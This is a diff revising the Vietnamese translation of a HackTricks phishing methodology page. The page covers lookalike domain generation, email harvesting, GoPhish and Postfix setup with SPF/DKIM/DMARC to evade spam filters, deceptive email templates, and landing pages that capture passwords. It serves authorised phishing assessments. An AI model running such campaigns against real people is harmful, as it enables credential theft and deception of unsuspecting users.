@@ -1,43 +1,43 @@
-# Phương pháp Phishing
+# <span class="translation-source-anchor" id="phishing-methodology"></span>Phương pháp lừa đảo phishing
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Phương pháp
+## <span class="translation-source-anchor" id="methodology"></span>Phương pháp
 
 1. Trinh sát nạn nhân
-   1. Chọn **domain của nạn nhân**.
-   2. Thực hiện một số hoạt động liệt kê web cơ bản, **tìm các cổng đăng nhập** mà nạn nhân sử dụng và **quyết định** cổng nào bạn sẽ **giả mạo**.
-   3. Sử dụng **OSINT** để **tìm email**.
+   1. Chọn **tên miền của nạn nhân**.
+   2. Thực hiện một số hoạt động dò tìm web cơ bản, **tìm các cổng đăng nhập** mà nạn nhân sử dụng và **quyết định** cổng nào bạn sẽ **giả mạo**.
+   3. Sử dụng một số kỹ thuật **OSINT** để **tìm địa chỉ email**.
 2. Chuẩn bị môi trường
-   1. **Mua domain** bạn sẽ sử dụng cho đợt đánh giá phishing
-   2. **Cấu hình các bản ghi liên quan đến dịch vụ email** (SPF, DMARC, DKIM, rDNS)
+   1. **Mua tên miền** mà bạn sẽ dùng cho đợt đánh giá phishing
+   2. **Cấu hình các bản ghi** liên quan đến dịch vụ email (SPF, DMARC, DKIM, rDNS)
    3. Cấu hình VPS với **gophish**
 3. Chuẩn bị chiến dịch
    1. Chuẩn bị **mẫu email**
-   2. Chuẩn bị **trang web** để đánh cắp thông tin xác thực
+   2. Chuẩn bị **trang web** để đánh cắp thông tin đăng nhập
 4. Khởi chạy chiến dịch!
 
-## Tạo các tên domain tương tự hoặc mua domain đáng tin cậy
+## <span class="translation-source-anchor" id="generate-similar-domain-names-or-buy-a-trusted-domain"></span>Tạo các tên miền tương tự hoặc mua một tên miền đáng tin cậy
 
-### Kỹ thuật biến đổi tên domain
+### <span class="translation-source-anchor" id="domain-name-variation-techniques"></span>Các kỹ thuật biến thể tên miền
 
-- **Keyword**: Tên domain **chứa** một **keyword** quan trọng của domain gốc (ví dụ: zelster.com-management.com).<sup>[[1]](#references)</sup>
-- **hypened subdomain**: Đổi **dấu chấm thành dấu gạch nối** trong subdomain (ví dụ: www-zelster.com).
-- **New TLD**: Sử dụng cùng domain với một **TLD mới** (ví dụ: zelster.org)
-- **Homoglyph**: **Thay thế** một chữ cái trong tên domain bằng **chữ cái trông tương tự** (ví dụ: zelfser.com).
+- **Từ khóa**: Tên miền **chứa** một **từ khóa** quan trọng của tên miền gốc (ví dụ: zelster.com-management.com).<sup>[[1]](#references)</sup>
+- **Tiểu miền có dấu gạch nối**: Thay **dấu chấm bằng dấu gạch nối** trong một tiểu miền (ví dụ: www-zelster.com).
+- **TLD mới**: Dùng cùng tên miền với một **TLD mới** (ví dụ: zelster.org)
+- **Ký tự đồng dạng**: **Thay thế** một chữ cái trong tên miền bằng **chữ cái trông tương tự** (ví dụ: zelfser.com).
 
 
 {{#ref}}
 homograph-attacks.md
 {{#endref}}
-- **Transposition:** **Đổi chỗ hai chữ cái** trong tên domain (ví dụ: zelsetr.com).
-- **Singularization/Pluralization**: Thêm hoặc xóa chữ “s” ở cuối tên domain (ví dụ: zeltsers.com).
-- **Omission**: **Xóa một** chữ cái khỏi tên domain (ví dụ: zelser.com).
-- **Repetition:** **Lặp lại một** chữ cái trong tên domain (ví dụ: zeltsser.com).
-- **Replacement**: Tương tự Homoglyph nhưng ít kín đáo hơn. Thay thế một chữ cái trong tên domain, có thể bằng một chữ cái nằm gần chữ cái gốc trên bàn phím (ví dụ: zektser.com).
-- **Subdomained**: Chèn một **dấu chấm** vào bên trong tên domain (ví dụ: ze.lster.com).
-- **Insertion**: **Chèn một chữ cái** vào tên domain (ví dụ: zerltser.com).
-- **Missing dot**: Nối TLD vào tên domain (ví dụ: zelstercom.com)
+- **Đảo vị trí:** **Đổi chỗ hai chữ cái** trong tên miền (ví dụ: zelsetr.com).
+- **Dạng số ít/số nhiều**: Thêm hoặc bỏ chữ “s” ở cuối tên miền (ví dụ: zeltsers.com).
+- **Lược bỏ**: **Bỏ đi một** chữ cái trong tên miền (ví dụ: zelser.com).
+- **Lặp lại:** **Lặp lại một** chữ cái trong tên miền (ví dụ: zeltsser.com).
+- **Thay thế**: Tương tự như homoglyph nhưng ít khó phát hiện hơn. Phương pháp này thay thế một chữ cái trong tên miền, có thể bằng chữ cái nằm gần chữ cái gốc trên bàn phím (ví dụ: zektser.com).
+- **Thêm tên miền phụ**: Chèn một **dấu chấm** vào bên trong tên miền (ví dụ: ze.lster.com).
+- **Chèn ký tự**: Phương pháp này **chèn thêm một chữ cái** vào tên miền (ví dụ: zerltser.com).
+- **Thiếu dấu chấm**: Nối TLD vào tên miền (ví dụ: zelstercom.com).
 
 **Công cụ tự động**
 
@@ -50,27 +50,27 @@ homograph-attacks.md
 - [https://dnstwister.report/](https://dnstwister.report)
 - [https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/](https://www.internetmarketingninjas.com/tools/free-tools/domain-typo-generator/)
 
-### Bitflipping
+### <span class="translation-source-anchor" id="bitflipping"></span>Đảo bit
 
-Có **khả năng một số bit được lưu trữ hoặc đang truyền tải tự động bị đảo trạng thái** do nhiều yếu tố như bão mặt trời, tia vũ trụ hoặc lỗi phần cứng.
+Có **khả năng một số bit được lưu trữ hoặc đang truyền tải có thể tự động bị đảo** do nhiều yếu tố như bão Mặt Trời, tia vũ trụ hoặc lỗi phần cứng.
 
-Khi khái niệm này được **áp dụng vào các yêu cầu DNS**, domain mà **máy chủ DNS nhận được** có thể không giống với domain được yêu cầu ban đầu.
+Khi khái niệm này được **áp dụng cho các yêu cầu DNS**, có thể **tên miền mà máy chủ DNS nhận được** không giống với tên miền được yêu cầu ban đầu.
 
-Ví dụ, việc sửa đổi một bit trong domain "windows.com" có thể biến nó thành "windnws.com."
+Ví dụ, việc thay đổi một bit trong tên miền "windows.com" có thể biến nó thành "windnws.com."
 
-Kẻ tấn công có thể **lợi dụng điều này bằng cách đăng ký nhiều domain bị ảnh hưởng bởi bit-flipping** có tên tương tự domain của nạn nhân. Mục đích của chúng là chuyển hướng người dùng hợp pháp đến hạ tầng của chúng.
+Kẻ tấn công có thể **lợi dụng điều này bằng cách đăng ký nhiều tên miền bị đảo bit** tương tự tên miền của nạn nhân. Mục đích của chúng là chuyển hướng người dùng hợp pháp đến cơ sở hạ tầng của chúng.
 
 Để biết thêm thông tin, hãy đọc [https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/).<sup>[[10]](#references)[[11]](#references)</sup>
 
-### Mua domain đáng tin cậy
+### <span class="translation-source-anchor" id="buy-a-trusted-domain"></span>Mua một tên miền đáng tin cậy
 
-Bạn có thể tìm kiếm domain đã hết hạn mà mình có thể sử dụng tại [https://www.expireddomains.net/](https://www.expireddomains.net).\
-Để đảm bảo domain đã hết hạn mà bạn định mua **đã có SEO tốt**, bạn có thể kiểm tra cách domain được phân loại tại:
+Bạn có thể tìm kiếm một tên miền hết hạn có thể sử dụng tại [https://www.expireddomains.net/](https://www.expireddomains.net).\
+Để đảm bảo tên miền hết hạn bạn định mua **đã có SEO tốt** , bạn có thể tìm xem tên miền đó được phân loại như thế nào trên:
 
 - [http://www.fortiguard.com/webfilter](http://www.fortiguard.com/webfilter)
 - [https://urlfiltering.paloaltonetworks.com/query/](https://urlfiltering.paloaltonetworks.com/query/)
 
-## Tìm email
+## <span class="translation-source-anchor" id="discovering-emails"></span>Tìm địa chỉ email
 
 - [https://github.com/laramies/theHarvester](https://github.com/laramies/theHarvester) (miễn phí 100%)
 - [https://phonebook.cz/](https://phonebook.cz) (miễn phí 100%)
@@ -78,27 +78,27 @@ Bạn có thể tìm kiếm domain đã hết hạn mà mình có thể sử d�
 - [https://hunter.io/](https://hunter.io)
 - [https://anymailfinder.com/](https://anymailfinder.com)
 
-Để **tìm thêm** địa chỉ email hợp lệ hoặc **xác minh những địa chỉ** bạn đã tìm thấy, bạn có thể kiểm tra xem mình có thể brute-force máy chủ SMTP của nạn nhân hay không. [Tìm hiểu cách xác minh/tìm địa chỉ email tại đây](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration).\
-Ngoài ra, đừng quên rằng nếu người dùng sử dụng **bất kỳ cổng web nào để truy cập email**, bạn có thể kiểm tra xem cổng đó có dễ bị **brute-force username** hay không và khai thác lỗ hổng nếu có thể.
+Để **tìm thêm** địa chỉ email hợp lệ hoặc **xác minh các địa chỉ** bạn đã tìm thấy, bạn có thể kiểm tra xem mình có thể brute-force máy chủ SMTP của nạn nhân hay không. [Tìm hiểu cách xác minh/tìm địa chỉ email tại đây](../../network-services-pentesting/pentesting-smtp/index.html#username-bruteforce-enumeration).\
+Ngoài ra, đừng quên rằng nếu người dùng sử dụng **bất kỳ cổng web nào để truy cập email**, bạn có thể kiểm tra xem cổng đó có dễ bị **brute-force tên người dùng** hay không, và khai thác lỗ hổng nếu có thể.
 
-## Cấu hình GoPhish
+## <span class="translation-source-anchor" id="configuring-gophish"></span>Cấu hình GoPhish
 
-### Cài đặt
+### <span class="translation-source-anchor" id="installation"></span>Cài đặt
 
 Bạn có thể tải xuống từ [https://github.com/gophish/gophish/releases/tag/v0.11.0](https://github.com/gophish/gophish/releases/tag/v0.11.0)
 
 Tải xuống và giải nén vào `/opt/gophish`, sau đó chạy `/opt/gophish/gophish`\
-Mật khẩu cho người dùng admin ở cổng 3333 sẽ được hiển thị trong đầu ra. Vì vậy, hãy truy cập cổng đó và dùng thông tin xác thực này để đổi mật khẩu admin. Bạn có thể cần tunnel cổng đó về máy cục bộ:
+Kết quả đầu ra sẽ cung cấp cho bạn mật khẩu của người dùng quản trị trên cổng 3333. Vì vậy, hãy truy cập cổng đó và dùng thông tin đăng nhập này để đổi mật khẩu quản trị. Bạn có thể cần chuyển tiếp cổng đó về máy cục bộ:
 
 ```bash
 ssh -L 3333:127.0.0.1:3333 <user>@<ip>
 ```
 
-### Cấu hình
+### <span class="translation-source-anchor" id="configuration"></span>Cấu hình
 
 **Cấu hình chứng chỉ TLS**
 
-Trước bước này, bạn cần **mua domain** định sử dụng và domain đó phải **trỏ** đến **IP của VPS** nơi bạn đang cấu hình **gophish**.
+Trước bước này, bạn cần **mua tên miền** mà mình định sử dụng và tên miền đó phải **trỏ** đến **địa chỉ IP của VPS** nơi bạn đang cấu hình **gophish**.
 
 ```bash
 DOMAIN="<domain>"
@@ -116,24 +116,24 @@ cp "/etc/letsencrypt/live/$DOMAIN/privkey.pem" /opt/gophish/ssl_keys/key.pem
 cp "/etc/letsencrypt/live/$DOMAIN/fullchain.pem" /opt/gophish/ssl_keys/key.crt​
 ```
 
-**Cấu hình Mail**
+**Cấu hình thư**
 
 Bắt đầu cài đặt: `apt-get install postfix`
 
-Sau đó thêm domain vào các file sau:
+Sau đó thêm tên miền vào các tệp sau:
 
-- **/etc/postfix/virtual_domains**
-- **/etc/postfix/transport**
-- **/etc/postfix/virtual_regexp**
+- `/etc/postfix/virtual_domains`
+- `/etc/postfix/transport`
+- `/etc/postfix/virtual_regexp`
 
-**Đồng thời thay đổi giá trị của các biến sau trong /etc/postfix/main.cf**
+Đồng thời thay đổi các biến này trong `/etc/postfix/main.cf`:
 
 `myhostname = <domain>`\
 `mydestination = $myhostname, <domain>, localhost.com, localhost`
 
-Cuối cùng, sửa các file **`/etc/hostname`** và **`/etc/mailname`** thành tên domain của bạn rồi **khởi động lại VPS.**
+Cuối cùng, sửa các tệp **`/etc/hostname`** và **`/etc/mailname`** thành tên miền của bạn, rồi **khởi động lại VPS.**
 
-Bây giờ, tạo một **DNS A record** cho `mail.<domain>` trỏ đến **địa chỉ IP** của VPS và một **DNS MX record** trỏ đến `mail.<domain>`
+Bây giờ, tạo một **bản ghi DNS A** của `mail.<domain>` trỏ đến **địa chỉ IP** của VPS và một **bản ghi DNS MX** trỏ đến `mail.<domain>`
 
 Bây giờ hãy thử gửi email:
 
@@ -144,8 +144,8 @@ echo "This is the body of the email" | mail -s "This is the subject line" test@e
 
 **Cấu hình Gophish**
 
-Dừng gophish và hãy cấu hình nó.\
-Sửa `/opt/gophish/config.json` thành như sau (lưu ý sử dụng https):
+Dừng Gophish rồi cấu hình chương trình.\
+Sửa `/opt/gophish/config.json` như sau (lưu ý dùng https):
 
 ```bash
 {
@@ -172,9 +172,9 @@ Sửa `/opt/gophish/config.json` thành như sau (lưu ý sử dụng https):
 }
 ```
 
-**Cấu hình dịch vụ gophish**
+**Cấu hình dịch vụ Gophish**
 
-Để tạo dịch vụ gophish có thể tự động khởi động và được quản lý như một dịch vụ, bạn có thể tạo tệp `/etc/init.d/gophish` với nội dung sau:
+Để tạo dịch vụ Gophish nhằm tự động khởi động và có thể quản lý dưới dạng dịch vụ, bạn có thể tạo tệp `/etc/init.d/gophish` với nội dung sau:
 
 ```bash
 #!/bin/bash
@@ -223,7 +223,7 @@ case $1 in
 esac
 ```
 
-Hoàn tất cấu hình dịch vụ và kiểm tra dịch vụ bằng cách:
+Hoàn tất cấu hình dịch vụ và kiểm tra bằng cách chạy:
 
 ```bash
 mkdir /var/log/gophish
@@ -236,66 +236,66 @@ ss -l | grep "3333\|443"
 service gophish stop
 ```
 
-## Cấu hình mail server và domain
+## <span class="translation-source-anchor" id="configuring-mail-server-and-domain"></span>Cấu hình máy chủ thư và tên miền
 
-### Chờ đợi & tạo uy tín
+### <span class="translation-source-anchor" id="wait--be-legit"></span>Chờ đợi và tạo độ tin cậy
 
-Domain càng lâu đời thì càng ít có khả năng bị đánh dấu là spam. Vì vậy, bạn nên chờ lâu nhất có thể (ít nhất 1 tuần) trước khi thực hiện đánh giá phishing. Ngoài ra, nếu bạn đăng một trang về lĩnh vực có uy tín thì domain sẽ có được uy tín tốt hơn.
+Tên miền càng cũ thì khả năng bị đánh dấu là thư rác càng thấp. Vì vậy, bạn nên chờ càng lâu càng tốt (ít nhất 1 tuần) trước khi đánh giá lừa đảo. Ngoài ra, nếu bạn đăng một trang về lĩnh vực có uy tín thì danh tiếng đạt được sẽ tốt hơn.
 
 Lưu ý rằng dù phải chờ một tuần, bạn vẫn có thể hoàn tất cấu hình mọi thứ ngay bây giờ.
 
-### Cấu hình bản ghi Reverse DNS (rDNS)
+### <span class="translation-source-anchor" id="configure-reverse-dns-rdns-record"></span>Cấu hình bản ghi Reverse DNS (rDNS)
 
-Thiết lập bản ghi rDNS (PTR) để phân giải địa chỉ IP của VPS thành tên domain.
+Thiết lập bản ghi rDNS (PTR) để phân giải địa chỉ IP của VPS thành tên miền.
 
-### Bản ghi Sender Policy Framework (SPF)
+### <span class="translation-source-anchor" id="sender-policy-framework-spf-record"></span>Bản ghi Sender Policy Framework (SPF)
 
-Bạn phải **cấu hình bản ghi SPF cho domain mới**. Nếu bạn chưa biết bản ghi SPF là gì, hãy [**đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#spf).
+Bạn phải **cấu hình bản ghi SPF cho tên miền mới**. Nếu bạn không biết bản ghi SPF là gì, hãy [**đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#spf).
 
-Bạn có thể dùng [https://www.spfwizard.net/](https://www.spfwizard.net) để tạo chính sách SPF (dùng IP của máy VPS).
+Bạn có thể dùng [https://www.spfwizard.net/](https://www.spfwizard.net) để tạo chính sách SPF (sử dụng IP của máy chủ VPS).
 
-![Biểu mẫu SPF Wizard để tạo bản ghi SPF cho domain phishing](<../../images/image (1037).png>)
+![Biểu mẫu SPF Wizard để tạo bản ghi SPF cho tên miền lừa đảo](<../../images/image (1037).png>)
 
-Đây là nội dung cần được thiết lập trong bản ghi TXT của domain:
+Đây là nội dung cần đặt trong bản ghi TXT của tên miền:
 
 ```bash
 v=spf1 mx a ip4:ip.ip.ip.ip ?all
 ```
 
-### Bản ghi Domain-based Message Authentication, Reporting & Conformance (DMARC)
+### <span class="translation-source-anchor" id="domain-based-message-authentication-reporting--conformance-dmarc-record"></span>Bản ghi DMARC (Domain-based Message Authentication, Reporting & Conformance)
 
-Bạn phải **cấu hình bản ghi DMARC cho domain mới**. Nếu bạn chưa biết bản ghi DMARC là gì, hãy [**đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#dmarc).
+Bạn phải **cấu hình bản ghi DMARC cho tên miền mới**. Nếu bạn không biết bản ghi DMARC là gì, hãy [**đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#dmarc).
 
-Bạn cần tạo một bản ghi DNS TXT mới, trỏ hostname `_dmarc.<domain>` đến nội dung sau:
+Bạn cần tạo một bản ghi DNS TXT mới trỏ đến tên máy chủ `_dmarc.<domain>` với nội dung sau:
 
 ```bash
 v=DMARC1; p=none
 ```
 
-### DomainKeys Identified Mail (DKIM)
+### <span class="translation-source-anchor" id="domainkeys-identified-mail-dkim"></span>Thư được xác thực bằng khóa miền (DKIM)
 
-Bạn phải **cấu hình DKIM cho domain mới**. Nếu bạn chưa biết bản ghi DKIM là gì, [**hãy đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#dkim).
+Bạn phải **cấu hình DKIM cho tên miền mới**. Nếu bạn không biết bản ghi DKIM là gì, hãy [**đọc trang này**](../../network-services-pentesting/pentesting-smtp/index.html#dkim).
 
 Hướng dẫn này dựa trên: [https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy).<sup>[[5]](#references)</sup>
 
 > [!TIP]
-> Bạn cần nối cả hai giá trị B64 mà khóa DKIM tạo ra:
+> Bạn cần nối hai giá trị B64 do khóa DKIM tạo ra:
 >
 > ```
 > v=DKIM1; h=sha256; k=rsa; p=MIIBIjANBgkqhkiG9w0BAQEFAAOCAQ8AMIIBCgKCAQEA0wPibdqPtzYk81njjQCrChIcHzxOp8a1wjbsoNtka2X9QXCZs+iXkvw++QsWDtdYu3q0Ofnr0Yd/TmG/Y2bBGoEgeE+YTUG2aEgw8Xx42NLJq2D1pB2lRQPW4IxefROnXu5HfKSm7dyzML1gZ1U0pR5X4IZCH0wOPhIq326QjxJZm79E1nTh3xj" "Y9N/Dt3+fVnIbMupzXE216TdFuifKM6Tl6O/axNsbswMS1TH812euno8xRpsdXJzFlB9q3VbMkVWig4P538mHolGzudEBg563vv66U8D7uuzGYxYT4WS8NVm3QBMg0QKPWZaKp+bADLkOSB9J2nUpk4Aj9KB5swIDAQAB
 > ```
 
-### Kiểm tra điểm cấu hình email của bạn
+### <span class="translation-source-anchor" id="test-your-email-configuration-score"></span>Kiểm tra điểm cấu hình email của bạn
 
-Bạn có thể làm điều đó bằng cách dùng [https://www.mail-tester.com/](https://www.mail-tester.com)\
+Bạn có thể thực hiện việc đó bằng [https://www.mail-tester.com/](https://www.mail-tester.com)\
 Chỉ cần truy cập trang và gửi email đến địa chỉ họ cung cấp:
 
 ```bash
 echo "This is the body of the email" | mail -s "This is the subject line" test-iimosa79z@srv1.mail-tester.com
 ```
 
-Bạn cũng có thể **kiểm tra cấu hình email** bằng cách gửi email đến `check-auth@verifier.port25.com` và **đọc phản hồi** (để làm việc này, bạn cần **mở** port **25** và xem phản hồi trong file _/var/mail/root_ nếu gửi email với tư cách root).\
-Đảm bảo bạn vượt qua tất cả các bài kiểm tra:
+Bạn cũng có thể **kiểm tra cấu hình email** bằng cách gửi email đến `check-auth@verifier.port25.com` và **đọc phản hồi** (để làm việc này, bạn cần **mở** cổng **25** và xem phản hồi trong tệp _/var/mail/root_ nếu bạn gửi email với tư cách root).\
+Hãy kiểm tra để đảm bảo bạn vượt qua tất cả các bài kiểm tra:
 
 ```bash
 ==========================================================
@@ -308,7 +308,7 @@ Sender-ID check:    pass
 SpamAssassin check: ham
 ```
 
-Bạn cũng có thể gửi **tin nhắn đến một tài khoản Gmail do bạn kiểm soát**, rồi kiểm tra **headers của email** trong hộp thư đến Gmail của bạn; `dkim=pass` phải xuất hiện trong trường header `Authentication-Results`.
+Bạn cũng có thể gửi **thư đến một tài khoản Gmail do bạn kiểm soát**, rồi kiểm tra **tiêu đề email** trong hộp thư đến Gmail của mình; `dkim=pass` sẽ xuất hiện trong trường tiêu đề `Authentication-Results`.
 
 ```
 Authentication-Results: mx.google.com;
@@ -316,33 +316,33 @@ Authentication-Results: mx.google.com;
        dkim=pass header.i=@example.com;
 ```
 
-### ​Gỡ khỏi danh sách đen Spamhouse
+### <span class="translation-source-anchor" id="removing-from-spamhouse-blacklist"></span>Gỡ khỏi danh sách đen Spamhouse
 
-Trang [www.mail-tester.com](https://www.mail-tester.com) có thể cho bạn biết liệu domain của bạn có bị spamhouse chặn hay không. Bạn có thể yêu cầu gỡ domain/IP tại: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
+Trang [www.mail-tester.com](https://www.mail-tester.com) có thể cho bạn biết tên miền của bạn có bị Spamhouse chặn hay không. Bạn có thể yêu cầu gỡ tên miền/IP của mình tại: ​[https://www.spamhaus.org/lookup/](https://www.spamhaus.org/lookup/)
 
-### Gỡ khỏi danh sách đen Microsoft
+### <span class="translation-source-anchor" id="removing-from-microsoft-blacklist"></span>Gỡ khỏi danh sách đen của Microsoft
 
-​​Bạn có thể yêu cầu gỡ domain/IP tại [https://sender.office.com/](https://sender.office.com).
+​​Bạn có thể yêu cầu gỡ tên miền/IP của mình tại [https://sender.office.com/](https://sender.office.com).
 
-## Tạo và khởi chạy chiến dịch GoPhish
+## <span class="translation-source-anchor" id="create--launch-gophish-campaign"></span>Tạo và khởi chạy chiến dịch GoPhish
 
-### Hồ sơ gửi
+### <span class="translation-source-anchor" id="sending-profile"></span>Hồ sơ gửi thư
 
-- Đặt một **tên để nhận diện** hồ sơ gửi
-- Quyết định tài khoản nào sẽ được dùng để gửi email phishing. Gợi ý: _noreply, support, servicedesk, salesforce..._
-- Bạn có thể để trống username và password, nhưng nhớ chọn Ignore Certificate Errors
+- Đặt một **tên để nhận diện** hồ sơ người gửi
+- Quyết định bạn sẽ gửi email lừa đảo từ tài khoản nào. Gợi ý: _noreply, support, servicedesk, salesforce..._
+- Bạn có thể để trống tên người dùng và mật khẩu, nhưng nhớ chọn Ignore Certificate Errors
 
-![Tạo và khởi chạy chiến dịch GoPhish - Hồ sơ gửi: Bạn có thể để trống username và password, nhưng nhớ chọn Ignore Certificate Errors](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
+![Tạo và khởi chạy chiến dịch GoPhish - Hồ sơ gửi: Bạn có thể để trống tên người dùng và mật khẩu, nhưng nhớ chọn Ignore Certificate Errors](<../../images/image (253) (1) (2) (1) (1) (2) (2) (3) (3) (5) (3) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (1) (10) (15) (2).png>)
 
 > [!TIP]
-> Bạn nên dùng chức năng "**Send Test Email**" để kiểm tra xem mọi thứ có hoạt động hay không.\
-> Tôi khuyên bạn nên **gửi email thử nghiệm đến các địa chỉ email 10min** để tránh bị đưa vào danh sách đen khi thử nghiệm.
+> Bạn nên dùng chức năng "**Send Test Email**" để kiểm tra xem mọi thứ có hoạt động bình thường không.\
+> Tôi khuyên bạn nên **gửi email thử nghiệm đến các địa chỉ email dùng một lần** để tránh bị đưa vào danh sách đen khi thử nghiệm.
 
-### Mẫu email
+### <span class="translation-source-anchor" id="email-template"></span>Mẫu email
 
-- Đặt một **tên để nhận diện** mẫu
-- Sau đó viết **tiêu đề** (đừng viết gì quá lạ, chỉ cần nội dung mà bạn có thể thấy trong một email thông thường)
-- Nhớ chọn "**Add Tracking Image**"
+- Đặt **tên để nhận diện** mẫu
+- Sau đó viết **tiêu đề** (không cần gì lạ, chỉ cần nội dung bạn có thể mong đợi đọc trong một email thông thường)
+- Đảm bảo bạn đã chọn "**Add Tracking Image**"
 - Viết **mẫu email** (bạn có thể dùng các biến như trong ví dụ sau):
 
 ```html
@@ -364,120 +364,120 @@ WRITE HERE SOME SIGNATURE OF SOMEONE FROM THE COMPANY
 </html>
 ```
 
-Lưu ý rằng **để tăng độ tin cậy của email**, bạn nên sử dụng chữ ký trong một email của khách hàng. Gợi ý:
+Lưu ý rằng **để tăng độ tin cậy của email**, bạn nên dùng chữ ký từ một email của khách hàng. Một số gợi ý:
 
-- Gửi email đến một **địa chỉ không tồn tại** và kiểm tra xem phản hồi có chữ ký hay không.
-- Tìm các **email công khai** như info@ex.com, press@ex.com hoặc public@ex.com, gửi email đến đó rồi chờ phản hồi.
-- Thử liên hệ với một email **hợp lệ đã tìm được** rồi chờ phản hồi.
+- Gửi email đến một **địa chỉ không tồn tại** và kiểm tra xem thư trả lời có chữ ký nào không.
+- Tìm **các địa chỉ email công khai** như info@ex.com, press@ex.com hoặc public@ex.com, gửi email cho họ và chờ phản hồi.
+- Thử liên hệ với **một địa chỉ email hợp lệ đã tìm được** và chờ phản hồi
 
-![Hồ sơ gửi - Mẫu email: Thử liên hệ với một email hợp lệ đã tìm được rồi chờ phản hồi](<../../images/image (80).png>)
+![Hồ sơ gửi - Mẫu email: Thử liên hệ với một địa chỉ email hợp lệ đã tìm được và chờ phản hồi](<../../images/image (80).png>)
 
 > [!TIP]
-> Mẫu email cũng cho phép **đính kèm tệp để gửi**. Nếu bạn cũng muốn đánh cắp NTLM challenge bằng một số tệp/tài liệu được tạo đặc biệt, [hãy đọc trang này](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md).
+> Mẫu email cũng cho phép **đính kèm tệp để gửi**. Nếu bạn cũng muốn đánh cắp các thử thách NTLM bằng một số tệp/tài liệu được tạo đặc biệt, [hãy đọc trang này](../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md).
 
-### Trang đích
+### <span class="translation-source-anchor" id="landing-page"></span>Trang đích
 
-- Điền **tên**
-- **Viết mã HTML** cho trang web. Lưu ý rằng bạn có thể **nhập** trang web.
-- Đánh dấu **Capture Submitted Data** và **Capture Passwords**
+- Viết **tên**
+- **Viết mã HTML** của trang web. Lưu ý rằng bạn có thể **nhập** các trang web.
+- Chọn **Capture Submitted Data** và **Capture Passwords**
 - Thiết lập **chuyển hướng**
 
-![Mẫu email - Trang đích: Đánh dấu Capture Submitted Data và Capture Passwords](<../../images/image (826).png>)
+![Mẫu email - Trang đích: Chọn Capture Submitted Data và Capture Passwords](<../../images/image (826).png>)
 
 > [!TIP]
-> Thông thường, bạn sẽ cần chỉnh sửa mã HTML của trang và thử nghiệm cục bộ (có thể dùng một máy chủ Apache) **cho đến khi hài lòng với kết quả.** Sau đó, viết mã HTML đó vào ô.\
-> Lưu ý rằng nếu cần **dùng tài nguyên tĩnh** cho HTML (có thể là một số trang CSS và JS), bạn có thể lưu chúng trong _**/opt/gophish/static/endpoint**_ rồi truy cập từ _**/static/\<filename>**_
+> Thông thường, bạn sẽ cần chỉnh sửa mã HTML của trang và thử nghiệm cục bộ (có thể dùng máy chủ Apache) **cho đến khi hài lòng với kết quả.** Sau đó, nhập mã HTML đó vào ô.\
+> Lưu ý rằng nếu cần **dùng một số tài nguyên tĩnh** cho HTML (chẳng hạn như các trang CSS và JS), bạn có thể lưu chúng trong _**/opt/gophish/static/endpoint**_ và sau đó truy cập chúng từ _**/static/\<filename>**_
 
 > [!TIP]
-> Để chuyển hướng, bạn có thể **chuyển người dùng đến trang web chính thức của nạn nhân**, hoặc chuyển họ đến _/static/migration.html_ chẳng hạn, hiển thị một **vòng xoay tải (**[**https://loading.io/**](https://loading.io)**) trong 5 giây rồi thông báo rằng quá trình đã thành công**.
+> Để chuyển hướng, bạn có thể **chuyển hướng người dùng đến trang web chính thức của nạn nhân** , hoặc chuyển hướng họ đến _/static/migration.html_ chẳng hạn, đặt **vòng quay tải (**[**https://loading.io/**](https://loading.io)**) trong 5 giây rồi thông báo rằng quá trình đã thành công**.
 
-### Người dùng & Nhóm
+### <span class="translation-source-anchor" id="users--groups"></span>Người dùng & Nhóm
 
 - Đặt tên
-- **Nhập dữ liệu** (lưu ý rằng để dùng mẫu trong ví dụ, bạn cần họ, tên và địa chỉ email của từng người dùng)
+- **Nhập dữ liệu** (lưu ý rằng để dùng mẫu cho ví dụ, bạn cần họ, tên và địa chỉ email của từng người dùng)
 
-![Trang đích - Người dùng & Nhóm: Nhập dữ liệu (lưu ý rằng để dùng mẫu trong ví dụ, bạn cần họ, tên và địa chỉ email của từng người dùng)](<../../images/image (163).png>)
+![Trang đích - Người dùng & Nhóm: Nhập dữ liệu (lưu ý rằng để dùng mẫu cho ví dụ, bạn cần họ, tên và địa chỉ email của từng người dùng)](<../../images/image (163).png>)
 
-### Chiến dịch
+### <span class="translation-source-anchor" id="campaign"></span>Chiến dịch
 
-Cuối cùng, tạo một chiến dịch bằng cách chọn tên, mẫu email, trang đích, URL, hồ sơ gửi và nhóm. Lưu ý rằng URL sẽ là liên kết được gửi cho nạn nhân.
+Cuối cùng, tạo chiến dịch bằng cách chọn tên, mẫu email, trang đích, URL, hồ sơ gửi và nhóm. Lưu ý rằng URL sẽ là liên kết được gửi cho các nạn nhân
 
-Lưu ý rằng **Hồ sơ gửi cho phép gửi email thử nghiệm để xem email Phishing cuối cùng sẽ trông như thế nào**:
+Lưu ý rằng **Hồ sơ gửi cho phép gửi email thử nghiệm để xem email lừa đảo cuối cùng sẽ trông như thế nào**:
 
